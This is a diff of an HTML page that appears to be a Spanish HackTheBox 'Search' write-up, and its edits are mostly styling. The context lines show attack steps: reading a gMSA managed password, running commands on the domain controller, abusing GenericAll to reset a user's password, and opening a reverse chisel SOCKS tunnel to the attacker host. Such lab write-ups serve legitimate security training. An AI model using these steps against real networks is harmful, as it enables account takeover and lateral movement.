@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -483,7 +482,7 @@ Archive:  Phishing_Attempt.xlsx
 </code></pre></div></div><br>
 
 <p class="plain-text">En el archivo <code class="language-plaintext highlighter-rouge">xl/worksheets/sheet1.xml</code> encontramos la configuraciónd de la protección, para quitarla basta con eliminar la etiqueta <code class="language-plaintext highlighter-rouge">sheetProtection</code> del xml</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&ltsheetProtection algorithmName="SHA-512" hashValue="hFq32ZstMEekuneGzHEfxeBZh3hnmO9nvv8qVHV8Ux+t+39/22E3pfr8aSuXISfrRV9UVfNEzidgv+Uvf8C5Tg==" saltValue="U9oZfaVCkz5jWdhs9AA8nA==" spinCount="100000" sheet="1" objects="1" scenarios="1"/></span>
 </code></pre></div></div><br>
 
@@ -640,7 +639,7 @@ Session completed.</span>
 <a href="/hackthebox/search/14.png" target="_blank"><div><p><img src="/hackthebox/search/14.png"></p></div></a>
 
 <p class="plain-text">Para explotarlo como <code class="language-plaintext highlighter-rouge">Sierra.Frye</code> obtenemos la contraseña de <code class="language-plaintext highlighter-rouge">BIR-ADFS-GMSA$</code> utilizando la propiedad <code class="language-plaintext highlighter-rouge">msDS-ManagedPassword</code> y definimos su credencial</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Sierra.Frye\Documents> </span><span class="ve">$GMSA </span><span class="c1">=</span><span class="p"> (</span><span class="am">Get-ADServiceAccount </span><span class="c1">-Identity </span><span class="az">'BIR-ADFS-GMSA' </span><span class="c1">-Properties </span><span class="az">'msDS-ManagedPassword'</span><span class="p">).</span><span class="az">'msDS-ManagedPassword'</span><span class="p">  
 PS C:\Users\Sierra.Frye\Documents> </span><span class="ve">$SecPassword </span><span class="c1">=</span><span class="p"> (</span><span class="am">ConvertFrom-ADManagedPasswordBlob </span><span class="ve">$GMSA</span><span class="p">).SecureCurrentPassword
 PS C:\Users\Sierra.Frye\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential BIR-ADFS-GMSA, </span><span class="ve">$SecPassword</span><span class="p">
@@ -648,14 +647,14 @@ PS C:\Users\Sierra.Frye\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Utilizando esta <code class="language-plaintext highlighter-rouge">credencial</code> de powershell podemos ejecutar comandos como el usuario <code class="language-plaintext highlighter-rouge">BIR-ADFS-GMSA$</code> en la máquina <code class="language-plaintext highlighter-rouge">Research</code> que es el controlador de dominio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Sierra.Frye\Documents> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">Research </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command</span><span class="p"> { </span><span class="am">whoami</span><span class="p"> }  
 search\bir-adfs-gmsa$
 PS C:\Users\Sierra.Frye\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya que este usuario tiene privilegios <code class="language-plaintext highlighter-rouge">GenericAll</code> sobre el usuario <code class="language-plaintext highlighter-rouge">Tristan.Davies</code> podemos simplemente cambiar su <code class="language-plaintext highlighter-rouge">contraseña</code> usando el comando <code class="language-plaintext highlighter-rouge">net</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\Sierra.Frye\Documents> </span><span class="am">Invoke-Command </span><span class="c1">-ComputerName </span><span class="p">Research </span><span class="c1">-Credential </span><span class="ve">$Cred </span><span class="c1">-Command </span><span class="p">{ </span><span class="am">net </span><span class="p">user Tristan.Davies password123# }  
 The command completed successfully.
 
@@ -696,7 +695,7 @@ PS C:\></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El servicio de <code class="language-plaintext highlighter-rouge">winrm</code> no esta disponible desde fuera sin embargo ahora podemos crear un <code class="language-plaintext highlighter-rouge">proxy</code> con <code class="language-plaintext highlighter-rouge">chisel</code> y asi poder tener acceso a todos los <code class="language-plaintext highlighter-rouge">puertos</code> internos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\> </span><span class="am">.\chisel</span><span class="p"> client 10.10.14.10:9999 R:socks  </span>
 </code></pre></div></div><br>
 
